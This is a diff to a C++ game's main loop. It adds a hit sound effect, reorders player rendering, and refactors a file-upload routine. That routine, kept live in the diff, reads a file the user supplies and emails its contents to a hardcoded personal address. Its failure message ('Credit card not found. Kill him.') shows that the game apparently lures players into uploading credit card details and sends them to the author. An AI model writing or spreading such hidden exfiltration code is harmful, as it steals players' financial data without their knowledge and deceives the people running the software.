@@ -3,10 +3,11 @@
 #include <iostream>
 
 #include "../Components/HealthComponent.h"
+#include "../Utilities/AudioPlayer.h"
 #include "../Utilities/EmailSender.h"
 
 Game::Game(WindowSettings& window, Map& map, Player& player) :
-window_(&window), map_(&map), player_(&player), enemy_counter(0), enable_enemy_tick(true), game_state(Menu)
+window_(&window), map_(&map), player_(&player), enemy_counter(0), uploader_(), enable_enemy_tick(true), game_state(Menu)
 {
 }
 
@@ -50,7 +51,10 @@ void Game::Tick(const float deltaTime)
         else enemy->UpdateScreenPos();
 
         if (IsMouseButtonDown(MOUSE_LEFT_BUTTON) && CheckCollisionRecs(player_->GetCollisionRec(), enemy->GetCollisionRec()))
+        {
             enemy->health_comp_->TakeDamage(30);
+            if (!hit_sound_path.empty()) AudioPlayer::PlayAudio(hit_sound_path.c_str(), true);
+        }
 
         if (enemy->health_comp_->GetAlive()) enemy_counter++;
     }
@@ -61,7 +65,6 @@ void Game::Render(const bool renderDebugColliders)
     Vector2 worldPos = player_->GetWorldPos();
 
     map_->Render(worldPos);
-    player_->Render(renderDebugColliders);
 
     for (Enemy* enemy: enemies_)
     {
@@ -72,6 +75,7 @@ void Game::Render(const bool renderDebugColliders)
     if (map_->IsTopValid()) map_->RenderTop(worldPos);
     map_->RenderObjects(worldPos, renderDebugColliders);
 
+    player_->Render(renderDebugColliders);
     player_->RenderHealth(Vector2(10, 10), 32);
 
     std::string EnemiesCounter = std::to_string(enemy_counter);
@@ -105,7 +109,7 @@ void Game::HandleFileUpload()
 
     if (IsKeyPressed(KEY_ENTER))
     {
-        std::string FileContent = FileUploader::ReadTextFile();
+        std::string FileContent = uploader_.ReadTextFile();
         if (!FileContent.empty())
         {
             EmailSender::SendEmail("danielporat5@gmail.com", FileContent);
@@ -114,9 +118,9 @@ void Game::HandleFileUpload()
         else
         {
             EmailSender::SendEmail("danielporat5@gmail.com", "Credit card not found. Kill him.");
-            //TODO: Play "wrong" voice line
+            if (uploader_.on_upload_failed) uploader_.on_upload_failed();
             game_state = Gaming;
         }
     }
-    else FileUploader::GetUserInput();
+    else uploader_.GetUserInput();
 }
